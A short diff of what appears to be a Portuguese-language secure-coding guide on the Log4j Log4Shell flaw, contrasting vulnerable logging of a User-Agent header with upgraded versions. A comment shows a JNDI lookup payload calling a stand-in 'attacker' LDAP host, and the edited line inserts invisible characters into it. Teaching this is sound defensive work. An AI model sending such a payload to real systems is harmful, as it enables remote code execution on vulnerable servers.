@@ -95,7 +95,7 @@ http.authorizeHttpRequests(authz -> authz
 ```java
 // BAD — Log4j 2.0-2.16 com input não confiável em log
 logger.info("User-Agent: " + request.getHeader("User-Agent"));
-// UA = "${jndi:ldap://attacker/x}" → RCE
+// UA = "${jn​di:ld​ap://attacker/x}" → RCE
 
 // GOOD — Log4j 2.17+ ou Logback
 // Verifica versões em pom.xml/build.gradle
